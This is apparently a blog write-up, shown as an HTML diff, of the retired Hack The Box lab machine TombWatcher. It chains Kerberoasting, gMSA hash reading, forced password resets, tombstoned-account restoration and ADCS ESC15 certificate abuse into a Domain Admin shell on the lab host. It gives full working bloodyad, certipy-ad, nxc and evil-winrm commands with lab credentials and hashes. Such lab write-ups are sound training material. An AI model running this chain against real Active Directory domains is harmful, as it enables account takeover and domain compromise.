@@ -1,0 +1,403 @@
+<!doctype html>
+<html lang="en" class="no-js theme-dark">
+<head>
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width, initial-scale=1">
+<title>TombWatcher — Anlen Jeban</title>
+<meta name="description" content="Targeted Kerberoasting, AddSelf and gMSA abuse, AD tombstone restoration, and ADCS ESC15 (EKUwu) to Domain Admin.">
+
+<link rel="canonical" href="https://an1en.github.io/writing/hackthebox-tombwatcher/">
+<meta property="og:type" content="article">
+<meta property="og:site_name" content="Anlen Jeban">
+<meta property="og:title" content="TombWatcher — Anlen Jeban">
+<meta property="og:description" content="Targeted Kerberoasting, AddSelf and gMSA abuse, AD tombstone restoration, and ADCS ESC15 (EKUwu) to Domain Admin.">
+<meta property="og:url" content="https://an1en.github.io/writing/hackthebox-tombwatcher/">
+<meta property="og:image" content="https://an1en.github.io/assets/img/og/hackthebox-tombwatcher.png">
+<meta property="og:image:width" content="1200">
+<meta property="og:image:height" content="630">
+<meta name="twitter:card" content="summary_large_image">
+<meta name="twitter:title" content="TombWatcher — Anlen Jeban">
+<meta name="twitter:description" content="Targeted Kerberoasting, AddSelf and gMSA abuse, AD tombstone restoration, and ADCS ESC15 (EKUwu) to Domain Admin.">
+<meta name="twitter:image" content="https://an1en.github.io/assets/img/og/hackthebox-tombwatcher.png">
+<meta name="twitter:site" content="@4n1En">
+<meta name="twitter:creator" content="@4n1En">
+<meta property="article:published_time" content="2026-12-19">
+
+<link rel="icon" href="../../favicon.svg?v=2" type="image/svg+xml">
+<link rel="icon" href="../../assets/img/favicon-32.png?v=2" sizes="32x32" type="image/png">
+<link rel="apple-touch-icon" href="../../assets/img/favicon-192.png?v=2">
+<link rel="preload" href="../../assets/fonts/source-serif-4-var-latin.woff2" as="font" type="font/woff2" crossorigin>
+<link rel="preload" href="../../assets/fonts/inter-var-latin.woff2" as="font" type="font/woff2" crossorigin>
+<link rel="stylesheet" href="../../assets/css/site.css">
+<script>document.documentElement.className=documentElement.className.replace('no-js','js');setTimeout(function(){document.documentElement.classList.add('is-ready')},1400);</script>
+</head>
+<body class="theme-dark case-page">
+<a class="skip-link" href="#main">Skip to content</a>
+<header class="site-header" data-header>
+  <div class="wrap header-inner">
+    <a class="wordmark" href="../../">ANLEN JEBAN</a>
+    <nav class="nav" aria-label="Primary">
+      <a href="../../writing/" aria-current="page">Writeups</a>
+      <a href="../../projects/">Projects</a>
+      <a href="../../about/">About</a>
+    </nav>
+    <a class="btn header-cta" href="mailto:anlenjeban7@gmail.com">Get in touch</a>
+    <details class="menu">
+      <summary class="menu__summary">Menu</summary>
+      <div class="menu__panel">
+        <nav aria-label="Mobile">
+          <a href="../../writing/">Writeups</a>
+          <a href="../../projects/">Projects</a>
+          <a href="../../about/">About</a>
+          <a href="mailto:anlenjeban7@gmail.com">Get in touch</a>
+        </nav>
+      </div>
+    </details>
+  </div>
+</header>
+<main id="main">
+
+<article class="post">
+  <div class="post-shell wrap">
+    <header class="post-head" data-reveal>
+      <h1 class="post-title">TombWatcher</h1>
+      <p class="post-deck">A retired Hack The Box Medium Windows Server 2019 Active Directory Domain Controller (<code>DC01.tombwatcher.htb</code>) chaining a six-hop BloodHound ACL path (<code>WriteSPN</code> → <code>AddSelf</code> → <code>ReadGMSAPassword</code> → <code>ForceChangePassword</code> → <code>WriteOwner</code>) with Active Directory tombstone restoration and ADCS <strong>ESC15 (EKUwu)</strong> to Domain Admin.</p>
+      <div class="post-dateline">
+        <time datetime="2026-12-19">December 2026</time>
+        <span>Hack The Box</span>
+        <span>6h 20m</span>
+        <span class="post-dateline__result">Rooted · +650 XP</span>
+      </div>
+      <ul class="post-tags" aria-label="Tags"><li>hackthebox</li><li>active-directory</li><li>adcs</li><li>esc15</li><li>tombstone</li></ul>
+    </header>
+
+    <aside class="post-rail"><nav class="toc" aria-label="On this page"><h2>Contents</h2><ul><li><a href="#overview">Overview</a></li><li><a href="#1-recon">1. Recon</a></li><li><a href="#2-targeted-kerberoasting">2. Targeted Kerberoasting</a></li><li><a href="#3-group-gmsa-abuse">3. Group &amp; gMSA Abuse</a></li><li><a href="#4-acl-chain-foothold">4. ACL Escalation &amp; WinRM Foothold</a></li><li><a href="#5-tombstone-restoration">5. AD Tombstone Restoration</a></li><li><a href="#6-adcs-esc15-domain-admin">6. ADCS ESC15 to Domain Admin</a></li><li><a href="#7-machine-solved">7. Machine Solved</a></li><li><a href="#summary">Summary</a></li></ul></nav></aside>
+    <div class="post-content">
+      <section class="attack post-attack" data-attack aria-labelledby="attack-title">
+        <h2 id="attack-title">Path at a glance</h2>
+        <p class="attack__lead">7 stages, in order. Select one to see what it gave me and the command that produced it.</p>
+        <div class="attack__stages" role="tablist" aria-label="Attack stages">
+          <button class="attack__stage" type="button" role="tab" id="stage-1" aria-controls="panel-1" aria-selected="true" tabindex="0" data-stage>Nmap &amp; BloodHound</button><button class="attack__stage" type="button" role="tab" id="stage-2" aria-controls="panel-2" aria-selected="false" tabindex="-1" data-stage>WriteSPN Kerberoast</button><button class="attack__stage" type="button" role="tab" id="stage-3" aria-controls="panel-3" aria-selected="false" tabindex="-1" data-stage>AddSelf &amp; gMSA</button><button class="attack__stage" type="button" role="tab" id="stage-4" aria-controls="panel-4" aria-selected="false" tabindex="-1" data-stage>ACL Chain → john</button><button class="attack__stage" type="button" role="tab" id="stage-5" aria-controls="panel-5" aria-selected="false" tabindex="-1" data-stage>Tombstone Restore</button><button class="attack__stage" type="button" role="tab" id="stage-6" aria-controls="panel-6" aria-selected="false" tabindex="-1" data-stage>ADCS ESC15</button><button class="attack__stage" type="button" role="tab" id="stage-7" aria-controls="panel-7" aria-selected="false" tabindex="-1" data-stage>PKINIT &amp; WinRM</button>
+        </div>
+        <div class="attack__panel" role="tabpanel" id="panel-1" aria-labelledby="stage-1" data-stage-panel><div><h3>DC01.tombwatcher.htb exposed</h3><p>A full TCP scan against 10.129.232.167 revealed a Windows Server 2019 Domain Controller for tombwatcher.htb with DNS, IIS, Kerberos, LDAP/LDAPS, SMB (signing required), WinRM, and ADWS.</p><p class="attack__gain">Gain: domain map &amp; entry creds (henry)</p></div><pre><code>nmap -sV -Pn -T4 -A -p- -oN enum.txt 10.129.232.167
+# DC01.tombwatcher.htb (Windows Server 2019 Build 17763)
+# 53, 80, 88, 135, 139, 389, 445, 464, 636, 3268, 3269, 5985, 9389</code></pre></div><div class="attack__panel" role="tabpanel" id="panel-2" aria-labelledby="stage-2" data-stage-panel hidden><div><h3>Targeted Kerberoasting via WriteSPN</h3><p>BloodHound showed henry held WriteSPN over alfred. Writing a dummy SPN with bloodyad, requesting the TGS via nxc, and cracking with hashcat mode 13100 recovered alfred’s password.</p><p class="attack__gain">Gain: alfred / basketball</p></div><pre><code>bloodyad --host dc01.tombwatcher.htb -d tombwatcher.htb -u henry -p 'H3nry_987TGV!' set object alfred servicePrincipalName -v 'tombwatcher/anlen'
+nxc ldap 10.129.232.167 -u henry -p 'H3nry_987TGV!' --kerberoasting kerb
+hashcat -m 13100 kerb /usr/share/wordlists/rockyou.txt
+# basketball</code></pre></div><div class="attack__panel" role="tabpanel" id="panel-3" aria-labelledby="stage-3" data-stage-panel hidden><div><h3>AddSelf into Infrastructure → gMSA hash</h3><p>alfred held AddSelf on the Infrastructure group, which held ReadGMSAPassword on ansible_dev$. Adding alfred to Infrastructure exposed the gMSA NTLM hash over LDAP.</p><p class="attack__gain">Gain: ansible_dev$ NTLM hash</p></div><pre><code>bloodyad --host dc01.tombwatcher.htb -d tombwatcher.htb -u alfred -p basketball add groupMember Infrastructure alfred
+nxc ldap 10.129.232.167 -u alfred -p basketball --gmsa
+# Account: ansible_dev$  NTLM: 46b5ec453966c07abaf79136529ce69c</code></pre></div><div class="attack__panel" role="tabpanel" id="panel-4" aria-labelledby="stage-4" data-stage-panel hidden><div><h3>ForceChangePassword &amp; WriteOwner to john</h3><p>ansible_dev$ held ForceChangePassword on sam, and sam held WriteOwner on john. Taking ownership, granting GenericAll, and resetting john’s password unlocked WinRM access and user.txt.</p><p class="attack__gain">Gain: john WinRM &amp; user flag</p></div><pre><code>bloodyad --host dc01.tombwatcher.htb -d tombwatcher.htb -u ansible_dev$ -p ':46b5ec453966c07abaf79136529ce69c' set password sam 'badaccess'
+bloodyad --host dc01.tombwatcher.htb -d tombwatcher.htb -u sam -p badaccess set owner john sam
+bloodyad --host dc01.tombwatcher.htb -d tombwatcher.htb -u sam -p badaccess add genericAll john sam
+bloodyad --host dc01.tombwatcher.htb -d tombwatcher.htb -u sam -p badaccess set password john 'oops!'
+evil-winrm -i 10.129.232.167 -u john -p 'oops!'</code></pre></div><div class="attack__panel" role="tabpanel" id="panel-5" aria-labelledby="stage-5" data-stage-panel hidden><div><h3>Resurrecting deleted cert_admin from Tombstones</h3><p>Certipy flagged an unresolved SID (...-1111) with Enrollment Rights on WebServer. Querying CN=Deleted Objects matched cert_admin (LastKnownParent: OU=ADCS), where john held GenericAll.</p><p class="attack__gain">Gain: cert_admin / gotit</p></div><pre><code>Get-ADObject -Filter 'objectSid -eq "S-1-5-21-1392491010-1358638721-2126982587-1111"' -IncludeDeletedObjects -Properties *
+Restore-ADObject -Identity "938182c3-bf0b-410a-9aaa-45c8e1a02ebf"
+bloodyad --host dc01.tombwatcher.htb -d tombwatcher.htb -u john -p 'oops!' set password cert_admin 'gotit'</code></pre></div><div class="attack__panel" role="tabpanel" id="panel-6" aria-labelledby="stage-6" data-stage-panel hidden><div><h3>ADCS ESC15 (EKUwu) on Schema v1 WebServer</h3><p>WebServer was Schema Version 1 with EnrolleeSuppliesSubject=True. Injecting the Certificate Request Agent EKU (1.3.6.1.4.1.311.20.2.1) turned cert_admin into an enrollment agent.</p><p class="attack__gain">Gain: cert_admin.pfx (Request Agent)</p></div><pre><code>certipy-ad req -ca tombwatcher-CA-1 -u cert_admin@tombwatcher.htb -p 'gotit' \
+  -dc-ip 10.129.232.167 -target-ip 10.129.232.167 \
+  -template WebServer -application-policies '1.3.6.1.4.1.311.20.2.1'</code></pre></div><div class="attack__panel" role="tabpanel" id="panel-7" aria-labelledby="stage-7" data-stage-panel hidden><div><h3>On-behalf-of enrollment &amp; PKINIT to Administrator</h3><p>Using cert_admin.pfx to enroll on the User template -on-behalf-of tombwatcher\administrator issued administrator.pfx. PKINIT returned Administrator’s NT hash for Evil-WinRM and root.txt.</p><p class="attack__gain">Gain: Domain Admin &amp; root flag</p></div><pre><code>certipy-ad req -ca tombwatcher-CA-1 -u cert_admin@tombwatcher.htb -p 'gotit' \
+  -dc-ip 10.129.232.167 -target-ip 10.129.232.167 \
+  -template User -on-behalf-of 'tombwatcher\administrator' -pfx cert_admin.pfx
+certipy-ad auth -dc-ip 10.129.232.167 -pfx administrator.pfx
+evil-winrm -i 10.129.232.167 -u administrator -H f61db423bebe3328d33af26741afe5fc</code></pre></div>
+      </section>
+
+      <details class="toc-mobile"><summary>Contents</summary><nav class="toc" aria-label="On this page"><h2>Contents</h2><ul><li><a href="#overview">Overview</a></li><li><a href="#1-recon">1. Recon</a></li><li><a href="#2-targeted-kerberoasting">2. Targeted Kerberoasting</a></li><li><a href="#3-group-gmsa-abuse">3. Group &amp; gMSA Abuse</a></li><li><a href="#4-acl-chain-foothold">4. ACL Escalation &amp; WinRM Foothold</a></li><li><a href="#5-tombstone-restoration">5. AD Tombstone Restoration</a></li><li><a href="#6-adcs-esc15-domain-admin">6. ADCS ESC15 to Domain Admin</a></li><li><a href="#7-machine-solved">7. Machine Solved</a></li><li><a href="#summary">Summary</a></li></ul></nav></aside>
+
+      <div class="prose prose--intro">
+        <h2 id="overview">Overview</h2>
+<p>TombWatcher is a retired Medium-rated Windows Server 2019 Active Directory box on Hack The Box (<code>10.129.232.167</code>, domain <code>tombwatcher.htb</code>). Starting from low-privilege user credentials (<code>henry</code> / <code>H3nry_987TGV!</code>), the path chains five distinct Active Directory object-control privileges into a WinRM foothold, then turns an orphaned SID in an ADCS template into full Domain Admin compromise by restoring a tombstoned account and abusing <strong>ESC15 (CVE-2024-49019 / EKUwu)</strong>.</p>
+        <figure class="post-lead" data-reveal><img src="../../assets/img/writeups/tombwatcher-1.webp" alt="Full Nmap scan results against DC01.tombwatcher.htb showing DNS, IIS, Kerberos, LDAP/LDAPS, SMB, and WinRM open." width="1303" height="1184" loading="eager" decoding="async"><figcaption>Nmap scan on TombWatcher: DC01.tombwatcher.htb running Windows Server 2019 Active Directory services.</figcaption></figure>
+      </div>
+
+      <div class="prose">
+<p>The full compromise breaks into five phases:</p>
+<ol>
+<li><strong>Targeted Kerberoasting</strong> — abusing <code>henry</code>’s <code>WriteSPN</code> over <code>alfred</code> to roast and crack <code>basketball</code></li>
+<li><strong>Group &amp; gMSA Abuse</strong> — using <code>alfred</code>’s <code>AddSelf</code> on <code>Infrastructure</code> to dump <code>ansible_dev$</code>’s gMSA NTLM hash</li>
+<li><strong>ACL Chain to WinRM</strong> — pivoting <code>ansible_dev$</code> → <code>sam</code> (<code>ForceChangePassword</code>) → <code>john</code> (<code>WriteOwner</code> + <code>GenericAll</code>) for WinRM access and <code>user.txt</code></li>
+<li><strong>Tombstone Restoration</strong> — mapping an orphaned SID on ADCS template <code>WebServer</code> to deleted <code>cert_admin</code>, restoring it into <code>OU=ADCS</code> where <code>john</code> holds <code>GenericAll</code></li>
+<li><strong>ADCS ESC15 → Domain Admin</strong> — exploiting Schema v1 <code>WebServer</code> with a Certificate Request Agent OID to enroll on behalf of <code>Administrator</code> and authenticate via PKINIT</li>
+</ol>
+
+<h2 id="1-recon">1. Recon</h2>
+<p>A full TCP scan against <code>10.129.232.167</code> maps the domain controller surface for <code>tombwatcher.htb</code>:</p>
+<pre><code class="language-bash">nmap -sV -Pn -T4 -A -p- -oN enum.txt 10.129.232.167
+</code></pre>
+<table>
+<thead>
+<tr>
+<th>Port</th>
+<th>Service</th>
+<th>Version / Notes</th>
+</tr>
+</thead>
+<tbody>
+<tr>
+<td>53/tcp</td>
+<td>DNS</td>
+<td>Simple DNS Plus</td>
+</tr>
+<tr>
+<td>80/tcp</td>
+<td>HTTP</td>
+<td><code>Microsoft IIS httpd 10.0</code></td>
+</tr>
+<tr>
+<td>88/tcp</td>
+<td>Kerberos</td>
+<td>Microsoft Windows Kerberos</td>
+</tr>
+<tr>
+<td>135/tcp, 139/tcp</td>
+<td>MSRPC / NetBIOS</td>
+<td>Windows RPC and NetBIOS</td>
+</tr>
+<tr>
+<td>389/tcp, 636/tcp, 3268/tcp, 3269/tcp</td>
+<td>LDAP / LDAPS / GC</td>
+<td><code>DC01.tombwatcher.htb</code> (<code>tombwatcher.htb</code>)</td>
+</tr>
+<tr>
+<td>445/tcp</td>
+<td>SMB</td>
+<td>SMB 3.1.1 (message signing enabled and required)</td>
+</tr>
+<tr>
+<td>5985/tcp</td>
+<td>WinRM</td>
+<td><code>Microsoft-HTTPAPI/2.0</code></td>
+</tr>
+<tr>
+<td>9389/tcp</td>
+<td>ADWS</td>
+<td><code>.NET Message Framing</code></td>
+</tr>
+</tbody>
+</table>
+<p>Add the DC hostname to <code>/etc/hosts</code>:</p>
+<pre><code class="language-text">10.129.232.167     DC01.tombwatcher.htb tombwatcher.htb DC01
+</code></pre>
+
+<h2 id="2-targeted-kerberoasting">2. Targeted Kerberoasting</h2>
+<p>Collecting BloodHound data with the starting credentials (<code>henry</code> / <code>H3nry_987TGV!</code>) shows that <code>HENRY@TOMBWATCHER.HTB</code> holds <strong><code>WriteSPN</code></strong> over <code>ALFRED@TOMBWATCHER.HTB</code>:</p>
+<figure><img src="../../assets/img/writeups/tombwatcher-2.webp" alt="BloodHound graph showing HENRY@TOMBWATCHER.HTB with WriteSPN outbound control over ALFRED@TOMBWATCHER.HTB." width="1008" height="427" loading="lazy" decoding="async"><figcaption>BloodHound identifies WriteSPN from henry to alfred.</figcaption></figure>
+<p>Assign a dummy SPN to <code>alfred</code> via <code>bloodyad</code>, request his TGS ticket with <code>nxc</code>, and crack it offline in <code>hashcat</code> mode <code>13100</code>:</p>
+<pre><code class="language-bash">bloodyad --host dc01.tombwatcher.htb -d tombwatcher.htb -u henry -p 'H3nry_987TGV!' set object alfred servicePrincipalName -v 'tombwatcher/anlen'
+</code></pre>
+<figure><img src="../../assets/img/writeups/tombwatcher-3.webp" alt="bloodyad updating alfred's servicePrincipalName to tombwatcher/anlen." width="1317" height="82" loading="lazy" decoding="async"><figcaption>Setting a custom SPN on alfred using bloodyad.</figcaption></figure>
+<pre><code class="language-bash">nxc ldap 10.129.232.167 -u henry -p 'H3nry_987TGV!' --kerberoasting kerb
+</code></pre>
+<figure><img src="../../assets/img/writeups/tombwatcher-4.webp" alt="NetExec dumping alfred's $krb5tgs$23$ Kerberoastable ticket over LDAP." width="1715" height="290" loading="lazy" decoding="async"><figcaption>Kerberoasting alfred via nxc ldap.</figcaption></figure>
+<pre><code class="language-bash">hashcat -m 13100 kerb /usr/share/wordlists/rockyou.txt
+# basketball
+</code></pre>
+<figure><img src="../../assets/img/writeups/tombwatcher-5.webp" alt="Hashcat cracking alfred's Kerberos TGS hash to password basketball." width="1697" height="768" loading="lazy" decoding="async"><figcaption>Hashcat recovers alfred’s password (basketball) from rockyou.txt.</figcaption></figure>
+
+<h2 id="3-group-gmsa-abuse">3. Group &amp; gMSA Abuse</h2>
+<p>Inspecting <code>alfred</code>’s outbound edges in BloodHound reveals <strong><code>AddSelf</code></strong> over the <code>INFRASTRUCTURE@TOMBWATCHER.HTB</code> group:</p>
+<figure><img src="../../assets/img/writeups/tombwatcher-6.webp" alt="BloodHound graph showing ALFRED with AddSelf rights over the INFRASTRUCTURE group." width="1073" height="449" loading="lazy" decoding="async"><figcaption>BloodHound shows AddSelf from alfred to Infrastructure.</figcaption></figure>
+<p>Add <code>alfred</code> to <code>Infrastructure</code> using <code>bloodyad</code>:</p>
+<pre><code class="language-bash">bloodyad --host dc01.tombwatcher.htb -d tombwatcher.htb -u alfred -p basketball add groupMember Infrastructure alfred
+</code></pre>
+<figure><img src="../../assets/img/writeups/tombwatcher-7.webp" alt="bloodyad adding alfred to the Infrastructure group." width="1133" height="58" loading="lazy" decoding="async"><figcaption>alfred added to the Infrastructure security group.</figcaption></figure>
+<p>Members of <code>Infrastructure</code> hold <strong><code>ReadGMSAPassword</code></strong> over the Group Managed Service Account <code>ANSIBLE_DEV$@TOMBWATCHER.HTB</code>. Querying gMSA passwords over LDAP via <code>nxc</code> extracts the NTLM hash directly:</p>
+<figure><img src="../../assets/img/writeups/tombwatcher-8.webp" alt="BloodHound graph showing INFRASTRUCTURE holding ReadGMSAPassword on ANSIBLE_DEV$." width="1010" height="302" loading="lazy" decoding="async"><figcaption>Infrastructure holds ReadGMSAPassword on ansible_dev$.</figcaption></figure>
+<pre><code class="language-bash">nxc ldap 10.129.232.167 -u alfred -p basketball --gmsa
+# Account: ansible_dev$   NTLM: 46b5ec453966c07abaf79136529ce69c
+</code></pre>
+<figure><img src="../../assets/img/writeups/tombwatcher-9.webp" alt="NetExec dumping ansible_dev$ gMSA NTLM hash 46b5ec453966c07abaf79136529ce69c." width="1410" height="101" loading="lazy" decoding="async"><figcaption>Dumping the gMSA NTLM hash for ansible_dev$.</figcaption></figure>
+
+<h2 id="4-acl-chain-foothold">4. ACL Escalation &amp; WinRM Foothold</h2>
+<p>Continuing along the BloodHound graph, <code>ANSIBLE_DEV$@TOMBWATCHER.HTB</code> has <strong><code>ForceChangePassword</code></strong> on <code>SAM@TOMBWATCHER.HTB</code>:</p>
+<figure><img src="../../assets/img/writeups/tombwatcher-10.webp" alt="BloodHound graph showing ANSIBLE_DEV$ with ForceChangePassword over SAM." width="1107" height="444" loading="lazy" decoding="async"><figcaption>ansible_dev$ holds ForceChangePassword on sam.</figcaption></figure>
+<p>Pass-the-hash with <code>bloodyad</code> resets <code>sam</code>’s password to <code>badaccess</code>:</p>
+<pre><code class="language-bash">bloodyad --host dc01.tombwatcher.htb -d tombwatcher.htb -u ansible_dev$ -p ':46b5ec453966c07abaf79136529ce69c' set password sam 'badaccess'
+</code></pre>
+<figure><img src="../../assets/img/writeups/tombwatcher-11.webp" alt="bloodyad resetting sam's password via ansible_dev$ NTLM hash." width="1368" height="68" loading="lazy" decoding="async"><figcaption>Resetting sam’s password using ansible_dev$’s gMSA hash.</figcaption></figure>
+<p><code>SAM@TOMBWATCHER.HTB</code> in turn holds <strong><code>WriteOwner</code></strong> over <code>JOHN@TOMBWATCHER.HTB</code>:</p>
+<figure><img src="../../assets/img/writeups/tombwatcher-12.webp" alt="BloodHound graph showing SAM holding WriteOwner over JOHN." width="976" height="319" loading="lazy" decoding="async"><figcaption>sam holds WriteOwner over john.</figcaption></figure>
+<p>Take ownership of <code>john</code>, grant <code>GenericAll</code> to <code>sam</code>, and reset <code>john</code>’s password to <code>oops!</code>:</p>
+<pre><code class="language-bash">bloodyad --host dc01.tombwatcher.htb -d tombwatcher.htb -u sam -p badaccess set owner john sam
+bloodyad --host dc01.tombwatcher.htb -d tombwatcher.htb -u sam -p badaccess add genericAll john sam
+bloodyad --host dc01.tombwatcher.htb -d tombwatcher.htb -u sam -p badaccess set password john 'oops!'
+</code></pre>
+<figure><img src="../../assets/img/writeups/tombwatcher-13.webp" alt="bloodyad replacing john's object owner with sam." width="1063" height="72" loading="lazy" decoding="async"><figcaption>Assigning sam as the owner of john.</figcaption></figure>
+<figure><img src="../../assets/img/writeups/tombwatcher-14.webp" alt="bloodyad granting sam GenericAll rights on john." width="1050" height="67" loading="lazy" decoding="async"><figcaption>Granting sam GenericAll over john.</figcaption></figure>
+<figure><img src="../../assets/img/writeups/tombwatcher-15.webp" alt="bloodyad resetting john's password to oops!." width="914" height="66" loading="lazy" decoding="async"><figcaption>Resetting john’s password to oops!.</figcaption></figure>
+<p>BloodHound shows two key privileges on <code>john</code>: membership in <strong><code>Remote Management Users</code></strong> and <strong><code>GenericAll</code></strong> over the <code>ADCS@TOMBWATCHER.HTB</code> Organizational Unit:</p>
+<figure><img src="../../assets/img/writeups/tombwatcher-16.webp" alt="BloodHound showing john as a member of Remote Management Users with GenericAll on OU=ADCS." width="814" height="401" loading="lazy" decoding="async"><figcaption>john belongs to Remote Management Users and controls OU=ADCS.</figcaption></figure>
+<p>Verify WinRM access with <code>nxc</code>, authenticate via <code>evil-winrm</code>, and read <code>user.txt</code>:</p>
+<pre><code class="language-bash">nxc winrm 10.129.232.167 -u john -p 'oops!'
+evil-winrm -i 10.129.232.167 -u john -p 'oops!'
+</code></pre>
+<figure><img src="../../assets/img/writeups/tombwatcher-17.webp" alt="NetExec confirming WinRM Pwn3d! access for tombwatcher.htb\john." width="1157" height="84" loading="lazy" decoding="async"><figcaption>WinRM access verified for john.</figcaption></figure>
+<pre><code class="language-powershell">type C:\Users\john\Desktop\user.txt
+[redacted]
+</code></pre>
+<figure><img src="../../assets/img/writeups/tombwatcher-18.webp" alt="Evil-WinRM session as john displaying C:\Users\john\Desktop\user.txt with the flag redacted." width="690" height="516" loading="lazy" decoding="async"><figcaption>User flag captured via Evil-WinRM as john (redacted).</figcaption></figure>
+
+<h2 id="5-tombstone-restoration">5. AD Tombstone Restoration</h2>
+<p>Because <code>john</code> had no local secrets in his home directory but held <code>GenericAll</code> on <code>OU=ADCS</code>, I enumerated ADCS with <code>certipy-ad</code>:</p>
+<pre><code class="language-bash">certipy-ad find -target dc01.tombwatcher.htb -u john -p 'oops!'
+</code></pre>
+<figure><img src="../../assets/img/writeups/tombwatcher-19.webp" alt="certipy-ad find logging Failed to lookup object with SID S-1-5-21-1392491010-1358638721-2126982587-1111." width="748" height="405" loading="lazy" decoding="async"><figcaption>Certipy reports an unresolved SID ending in -1111.</figcaption></figure>
+<p>In the generated report, the <code>WebServer</code> template (<code>Schema Version: 1</code>, <code>EnrolleeSuppliesSubject: True</code>) lists the unresolved SID <code>S-1-5-21-1392491010-1358638721-2126982587-1111</code> under both <code>Enrollment Rights</code> and <code>Write Property Enroll</code>:</p>
+<figure><img src="../../assets/img/writeups/tombwatcher-20.webp" alt="Certipy WebServer template details showing EnrolleeSuppliesSubject True and orphaned SID -1111 with Enrollment Rights." width="997" height="547" loading="lazy" decoding="async"><figcaption>WebServer template ACL references orphaned SID -1111.</figcaption></figure>
+<p>An unresolved SID on an active ACL points to a deleted principal. Querying Active Directory’s <code>Deleted Objects</code> container from <code>john</code>’s WinRM session surfaces three deleted <code>cert_admin</code> objects — and filtering directly on <code>...-1111</code> confirms <code>ObjectGUID: 938182c3-bf0b-410a-9aaa-45c8e1a02ebf</code> with <code>LastKnownParent: OU=ADCS,DC=tombwatcher,DC=htb</code>:</p>
+<pre><code class="language-powershell">Get-ADObject -Filter 'isDeleted -eq $true' -IncludeDeletedObjects -Properties cn,objectSid,isDeleted | Where-Object { $_.isDeleted -eq $true }
+Get-ADObject -Filter 'objectSid -eq "S-1-5-21-1392491010-1358638721-2126982587-1111"' -IncludeDeletedObjects -Properties *
+</code></pre>
+<figure><img src="../../assets/img/writeups/tombwatcher-21.webp" alt="PowerShell Get-ADObject -IncludeDeletedObjects listing three deleted cert_admin objects in CN=Deleted Objects." width="1038" height="683" loading="lazy" decoding="async"><figcaption>Deleted Objects container reveals three tombstoned cert_admin accounts.</figcaption></figure>
+<figure><img src="../../assets/img/writeups/tombwatcher-22.webp" alt="Full properties of deleted cert_admin showing LastKnownParent OU=ADCS,DC=tombwatcher,DC=htb and ObjectGUID 938182c3-bf0b-410a-9aaa-45c8e1a02ebf." width="1157" height="753" loading="lazy" decoding="async"><figcaption>SID -1111 maps to cert_admin with LastKnownParent set to OU=ADCS.</figcaption></figure>
+<p>Restoring that GUID places <code>cert_admin</code> back into <code>OU=ADCS</code>, where <code>john</code>’s inherited <code>GenericAll</code> gives full control over the resurrected account:</p>
+<pre><code class="language-powershell">Restore-ADObject -Identity "938182c3-bf0b-410a-9aaa-45c8e1a02ebf"
+</code></pre>
+<figure><img src="../../assets/img/writeups/tombwatcher-23.webp" alt="Restore-ADObject restoring cert_admin GUID 938182c3-bf0b-410a-9aaa-45c8e1a02ebf." width="951" height="24" loading="lazy" decoding="async"><figcaption>Restoring the deleted cert_admin account into OU=ADCS.</figcaption></figure>
+<pre><code class="language-bash">bloodyad --host dc01.tombwatcher.htb -d tombwatcher.htb -u john -p 'oops!' set password cert_admin 'gotit'
+</code></pre>
+<figure><img src="../../assets/img/writeups/tombwatcher-24.webp" alt="bloodyad resetting restored cert_admin password to gotit as john." width="1022" height="51" loading="lazy" decoding="async"><figcaption>Resetting cert_admin’s password via john’s GenericAll on OU=ADCS.</figcaption></figure>
+
+<h2 id="6-adcs-esc15-domain-admin">6. ADCS ESC15 to Domain Admin</h2>
+<p>Enumerating ADCS again as <code>cert_admin</code> confirms active enrollment permissions on the Schema Version 1 <code>WebServer</code> template:</p>
+<pre><code class="language-bash">certipy-ad find -target dc01.tombwatcher.htb -u cert_admin -p 'gotit' -stdout
+</code></pre>
+<figure><img src="../../assets/img/writeups/tombwatcher-25.webp" alt="certipy-ad find running as cert_admin against DC01.tombwatcher.htb." width="950" height="321" loading="lazy" decoding="async"><figcaption>Certipy enumeration under the restored cert_admin identity.</figcaption></figure>
+<p>Because <code>WebServer</code> uses <strong>Schema Version 1</strong> and the CA is vulnerable to <strong>ESC15 (EKUwu / CVE-2024-49019)</strong>, the requester can supply arbitrary application policies that override the template’s <code>Server Authentication</code> EKU. Request a certificate with the <strong>Certificate Request Agent</strong> OID (<code>1.3.6.1.4.1.311.20.2.1</code>):</p>
+<pre><code class="language-bash">certipy-ad req -ca tombwatcher-CA-1 -u cert_admin@tombwatcher.htb -p 'gotit' \
+  -dc-ip 10.129.232.167 -target-ip 10.129.232.167 \
+  -template WebServer \
+  -application-policies '1.3.6.1.4.1.311.20.2.1'
+</code></pre>
+<figure><img src="../../assets/img/writeups/tombwatcher-26.webp" alt="Certipy requesting a WebServer certificate with Certificate Request Agent application policy 1.3.6.1.4.1.311.20.2.1, saved to cert_admin.pfx." width="955" height="234" loading="lazy" decoding="async"><figcaption>Issuing cert_admin.pfx with the Certificate Request Agent EKU via ESC15.</figcaption></figure>
+<p>Use the enrollment agent certificate (<code>cert_admin.pfx</code>) to request a certificate from the <code>User</code> template <strong>on behalf of</strong> <code>tombwatcher\administrator</code>:</p>
+<pre><code class="language-bash">certipy-ad req -ca tombwatcher-CA-1 -u cert_admin@tombwatcher.htb -p 'gotit' \
+  -dc-ip 10.129.232.167 -target-ip 10.129.232.167 \
+  -template User -on-behalf-of 'tombwatcher\administrator' -pfx cert_admin.pfx
+</code></pre>
+<figure><img src="../../assets/img/writeups/tombwatcher-27.webp" alt="Certipy enrolling on the User template on behalf of tombwatcher\administrator, saving administrator.pfx." width="815" height="216" loading="lazy" decoding="async"><figcaption>Enrolling as tombwatcher\administrator using the Request Agent certificate.</figcaption></figure>
+<p>Authenticate with <code>administrator.pfx</code> via PKINIT to retrieve a TGT and extract <code>Administrator</code>’s NT hash (<code>f61db423bebe3328d33af26741afe5fc</code>):</p>
+<pre><code class="language-bash">certipy-ad auth -dc-ip 10.129.232.167 -pfx administrator.pfx
+</code></pre>
+<figure><img src="../../assets/img/writeups/tombwatcher-28.webp" alt="Certipy PKINIT authentication returning TGT and NT hash for administrator@tombwatcher.htb." width="1039" height="223" loading="lazy" decoding="async"><figcaption>PKINIT recovers Administrator’s TGT and NT hash.</figcaption></figure>
+<p>Log in via <code>evil-winrm</code> with pass-the-hash and capture <code>root.txt</code>:</p>
+<pre><code class="language-bash">evil-winrm -i 10.129.232.167 -u administrator -H f61db423bebe3328d33af26741afe5fc
+</code></pre>
+<pre><code class="language-powershell">type C:\Users\Administrator\Desktop\root.txt
+[redacted]
+</code></pre>
